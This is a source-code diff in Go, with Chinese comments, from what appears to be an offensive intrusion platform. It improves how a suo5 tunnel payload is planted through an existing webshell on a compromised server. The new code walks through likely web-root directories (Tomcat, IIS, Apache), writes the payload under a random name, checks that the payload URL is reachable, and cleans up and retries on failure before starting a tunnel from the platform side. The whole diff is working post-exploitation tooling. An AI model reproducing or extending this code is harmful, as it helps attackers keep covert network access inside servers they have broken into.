@@ -110,6 +110,56 @@ func joinRemotePath(dir, name string) string {
 	return dir + "/" + name
 }
 
+// remoteJoin 按 dir 的分隔符风格拼多段路径（空段跳过）。纯函数。
+func remoteJoin(dir string, parts ...string) string {
+	sep := "/"
+	if strings.Contains(dir, `\`) {
+		sep = `\`
+	}
+	out := strings.TrimRight(dir, "/\\")
+	for _, p := range parts {
+		p = strings.Trim(p, "/\\")
+		if p == "" {
+			continue
+		}
+		out += sep + p
+	}
+	return out
+}
+
+// payloadDirCandidates 返回 payload 的候选写入目录，按可信度排列。纯函数。
+//
+// 第一个候选是「pwd + shell URL 的目录段」——Apache/IIS 的进程 CWD 通常就是
+// Web 根，这也是历史行为。后面的候选针对「CWD 不是 Web 根」的服务器（最典型是
+// Tomcat：CWD 为 CATALINA_HOME，Web 根在 webapps/ROOT 下）。排序不影响正确性：
+// 每个候选都要经 payload URL 实取验收，验收不过就回滚换下一个。
+//
+// pwdDir 是目标侧 pwd 回显，urlDir 是 webshell URL 的目录段（如 "/hptest"）。
+func payloadDirCandidates(pwdDir, urlDir string) []string {
+	rel := strings.Trim(urlDir, "/\\")
+	if rel == "." {
+		rel = ""
+	}
+	var roots []string
+	if strings.Contains(pwdDir, `\`) {
+		// Windows/IIS：inetpub\wwwroot 是默认根，%~dp0 常见在站点目录。
+		roots = []string{"", `webapps\ROOT`, `wwwroot`, `inetpub\wwwroot`}
+	} else {
+		roots = []string{"", "webapps/ROOT", "webapps", "www", "html", "htdocs", "public_html", "public"}
+	}
+	seen := make(map[string]bool, len(roots))
+	out := make([]string, 0, len(roots))
+	for _, r := range roots {
+		d := remoteJoin(pwdDir, r, rel)
+		if seen[d] {
+			continue
+		}
+		seen[d] = true
+		out = append(out, d)
+	}
+	return out
+}
+
 // parsePwd 从 pwd 回显取目标侧工作目录（首行非空），并拒绝要内联进 sh 的危险
 // 字符（引号/反引号/$/分号）。纯函数。
 func parsePwd(out string) (string, error) {
@@ -229,8 +279,11 @@ func (m *Manager) deploySuo5(ctx context.Context, p *Plan) (*db.TunnelRecord, er
 
 // deploySuo5Into 按层推进，每层成功即落台账（供断链重拉）。
 func (m *Manager) deploySuo5Into(ctx context.Context, id int64, sess session.Session, p *Plan) error {
-	// 层 1：目标侧定位 webshell 所在目录（会话 cwd 即马的目录）并以随机名写入
-	// payload(session.WriteFile 内部二进制安全分块）。
+	// 层 1+2：定位「写得进去且 URL 真能取到」的目录并以随机名写入 payload。
+	// pwd 只是起点而不是答案：Apache/IIS 的进程 CWD 通常就是 Web 根，但 Tomcat
+	// 的 CWD 是 CATALINA_HOME，Web 根在 webapps/ROOT 下——实测 JSP 马的
+	// pwd=/usr/local/tomcat，payload 写那里后 payload URL 直接 404。
+	// 所以每个候选目录都以 payload URL 实取验收，不过就换下一个，不靠猜。
 	data, err := os.ReadFile(filepath.Join(m.suo5PayloadsDir, p.PayloadFile))
 	if err != nil {
 		return fmt.Errorf("层 payload_write: 读本地 payload 失败： %w", err)
@@ -243,17 +296,34 @@ func (m *Manager) deploySuo5Into(ctx context.Context, id int64, sess session.Ses
 	if err != nil {
 		return fmt.Errorf("层 payload_write: %w", err)
 	}
-	p.PayloadPath = joinRemotePath(dir, p.PayloadName)
-	if err := sess.WriteFile(ctx, p.PayloadPath, data); err != nil {
-		return fmt.Errorf("层 payload_write: 会话写入 %s 失败： %w", p.PayloadPath, err)
+	urlDir := "/"
+	if u, perr := urlpkg.Parse(p.PayloadURL); perr == nil {
+		urlDir = path.Dir(u.Path)
+	}
+	var tried []string
+	var lastErr error
+	for _, cand := range payloadDirCandidates(dir, urlDir) {
+		p.PayloadPath = joinRemotePath(cand, p.PayloadName)
+		if werr := sess.WriteFile(ctx, p.PayloadPath, data); werr != nil {
+			lastErr = fmt.Errorf("会话写入 %s 失败： %w", p.PayloadPath, werr)
+			tried = append(tried, p.PayloadPath+" 写入失败")
+			continue
+		}
+		// 平台 HTTP 直连探测 payload URL（可达且非 404;GET 不带隧道参数时
+		// payload 可能回错误页，只要不是 404 就证明文件在 Web 根下生效）。
+		if perr := probePayloadURL(ctx, p.PayloadURL); perr != nil {
+			lastErr = perr
+			tried = append(tried, p.PayloadPath+" URL 不可达")
+			_, _, _ = sess.Exec(ctx, remoteRemoveCmd(p.PayloadFile, p.PayloadPath), probeTimeout)
+			continue
+		}
+		lastErr = nil
+		break
+	}
+	if lastErr != nil {
+		return fmt.Errorf("层 payload_url: %w（已试：%s）", lastErr, strings.Join(tried, "；"))
 	}
 	m.saveParams(ctx, id, p)
-
-	// 层 2：平台 HTTP 直连探测 payload URL（可达且非 404;GET 不带隧道参数时
-	// payload 可能回错误页，只要不是 404 就证明文件在 Web 根下生效）。
-	if err := probePayloadURL(ctx, p.PayloadURL); err != nil {
-		return fmt.Errorf("层 payload_url: %w", err)
-	}
 
 	// 层 3：平台侧起 suo5 CLI(--auth 必启用，口令随 deploy_params 持久化）。
 	logFile, err := os.OpenFile(p.ServerLog, os.O_CREATE|os.O_WRONLY|os.O_APPEND, 0o600)
